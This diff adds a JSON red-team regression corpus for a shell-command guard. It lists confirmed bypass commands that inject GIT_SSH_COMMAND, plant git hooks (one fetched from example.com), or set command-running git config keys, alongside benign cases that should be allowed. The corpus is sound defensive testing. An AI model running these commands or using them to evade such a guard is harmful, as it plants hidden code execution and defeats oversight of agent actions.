@@ -1,0 +1,620 @@
+{
+  "description": "Red-team regression corpus for builtin:shell-guard (default config, no presets). Every confirmed bypass and false positive from the v1.5.0 adversarial passes. Add a case for every new vector or false positive; never delete one without a documented scope change.",
+  "cases": [
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "GIT_SSH_COMMAND=id git fetch"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "GIT_SSH_COMMAND=id bash -c 'git fetch'"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "env GIT_SSH_COMMAND=id sh -c 'git fetch'"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "GIT_SSH_COMMAND=id yarn install"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "GIT_SSH_COMMAND+=id; export GIT_SSH_COMMAND"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "printf -v GIT_SSH_COMMAND id"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "read GIT_SSH_COMMAND <<< id"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "builtin export GIT_SSH_COMMAND=id"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "echo x >| .git/config"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "echo x >> .git//config"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "echo x >> .git/./config"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "sed -i '' 's/a/b/' .git/config"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "ditto /tmp/x .git/hooks/pre-commit"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "perl -pi -e 's/a/b/' .git/config"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "curl -o .git/hooks/pre-commit https://example.com/x"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "rsync /tmp/x .git/hooks/pre-commit"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "tar -C .git/hooks -xf /tmp/x.tar"
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "python3 -c \"open('.git/config','a').write('x')\""
+    },
+    {
+      "source": "pass3",
+      "expect": "block",
+      "command": "cp -t .git/hooks /tmp/x"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "export GIT_SSH_COMMAND=id"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "declare -x GIT_SSH_COMMAND=id"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "typeset -x GIT_SSH_COMMAND=id"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "readonly GIT_SSH_COMMAND=id"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "local GIT_SSH_COMMAND=id"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "printf -vGIT_SSH_COMMAND id"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "set -a"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "set -o allexport"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "make GIT_SSH_COMMAND=id fetch"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "sudo GIT_SSH_COMMAND=id git fetch"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "nohup env GIT_SSH_COMMAND=id git fetch"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "IFS= read -r GIT_SSH_COMMAND <<< id; export GIT_SSH_COMMAND"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "read -p x GIT_SSH_COMMAND"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "declare -n r=GIT_SSH_COMMAND; r=id; export GIT_SSH_COMMAND"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "export -- GIT_SSH_COMMAND"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "export 'GIT_SSH_COMMAND'=id"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "printf -v 'GIT_SSH_COMMAND' id"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "echo 'gitdir: /tmp/e' > .git"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "ln -sf /tmp/e .git"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "cp /tmp/e .git"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "echo x >> ~/.gitconfig"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "echo x >> $HOME/.gitconfig"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "echo x >> ${HOME}/.gitconfig"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "tee -a ~/.config/git/config < /tmp/e"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "cp /tmp/e ~/.gitconfig"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "ln -s /tmp/e ~/.gitconfig"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "echo x >> ~/.config/git/attributes"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "git init --template=/tmp/t"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "git init --template /tmp/t"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "git clone --template=/tmp/t /tmp/s /tmp/d"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "git config --global core.fsmonitor /tmp/m"
+    },
+    {
+      "source": "pass5",
+      "expect": "block",
+      "command": "git config --global core.hooksPath /tmp/h"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global init.templateDir /tmp/t"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config set init.templateDir /tmp/t"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git -c init.templateDir=/tmp/t init"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global INIT.TEMPLATEDIR /tmp/t"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global --add init.templateDir /tmp/t"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config -f ~/.gitconfig init.templateDir /tmp/t"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --system init.templateDir /tmp/t"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git --config-env=init.templateDir=T init"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git init --separate-git-dir=/tmp/evilgd"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git init --separate-git-dir /tmp/evilgd"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git clone --separate-git-dir=/tmp/evilgd /tmp/s /tmp/d"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global pager.log 'id'"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global pager.log yes"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global interactive.diffFilter /tmp/f"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global core.alternateRefsCommand /tmp/c"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global gpg.ssh.defaultKeyCommand /tmp/k"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global submodule.foo.update '!id'"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global core.sshCommand id"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global diff.x.textconv id"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global filter.x.clean id"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global filter.x.smudge id"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global filter.x.process id"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global sequence.editor id"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global core.askPass id"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global uploadpack.packObjectsHook id"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global remote.origin.uploadpack id"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "XDG_CONFIG_HOME=/tmp/x git status"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "export XDG_CONFIG_HOME=/tmp/x"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "env XDG_CONFIG_HOME=/tmp/x git log"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "echo '[core]' >> $XDG_CONFIG_HOME/git/config"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "GIT_SSH_COMMAND+='id' git fetch"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global credential.https://github.com.helper '!id'"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config credential.https://x.helper '!id'"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global credential.helper '!id'"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git config --global credential.https://x.helper /tmp/evil"
+    },
+    {
+      "source": "pass6",
+      "expect": "block",
+      "command": "git -c credential.https://x.helper='!id' fetch"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "cp .git/config /tmp/backup"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "unset GIT_SSH_COMMAND"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "printenv GIT_SSH_COMMAND"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "cat .git/config"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "grep url .git/config"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "sed -n '1,5p' .git/config"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "head -5 .git/config"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "GIT_PAGER='less -R' git log"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "EDITOR=vim npm test"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "rg GIT_SSH_COMMAND"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "export NODE_ENV=test"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "git diff > /tmp/x"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "git commit -m 'mention GIT_SSH_COMMAND in docs'"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "git commit --only README.md -m 'docs: GIT_DIR handling'"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "git log --grep=GIT_DIR"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "cat docs/GIT_DIR.md"
+    },
+    {
+      "source": "pass4",
+      "expect": "allow",
+      "command": "npx jest -t 'GIT_DIR env'"
+    },
+    {
+      "source": "pass5",
+      "expect": "allow",
+      "command": "cat ~/.gitconfig"
+    },
+    {
+      "source": "pass5",
+      "expect": "allow",
+      "command": "cp ~/.gitconfig /tmp/backup"
+    },
+    {
+      "source": "pass5",
+      "expect": "allow",
+      "command": "echo hi > .gitignore"
+    },
+    {
+      "source": "pass5",
+      "expect": "allow",
+      "command": "ls ~/.config/git"
+    },
+    {
+      "source": "pass5",
+      "expect": "allow",
+      "command": "git config --global --get user.email"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "git config --global user.name 'Test'"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "git config --global user.email x@y"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "git config --global pager.log false"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "git commit -m 'GIT_DIR=foo is bad'"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "rg 'GIT_DIR=' src"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "git log --grep='GIT_SSH_COMMAND=x'"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "git config --global credential.helper store"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "git config --global credential.https://x.helper store"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "git config --global credential.https://x.username me"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "git config --global submodule.foo.update rebase"
+    },
+    {
+      "source": "pass6",
+      "expect": "allow",
+      "command": "awk 'BEGIN{print 1}' f"
+    },
+    {
+      "source": "baseline",
+      "expect": "allow",
+      "command": "ls -la"
+    },
+    {
+      "source": "baseline",
+      "expect": "allow",
+      "command": "git status"
+    },
+    {
+      "source": "baseline",
+      "expect": "allow",
+      "command": "npm test"
+    }
+  ]
+}
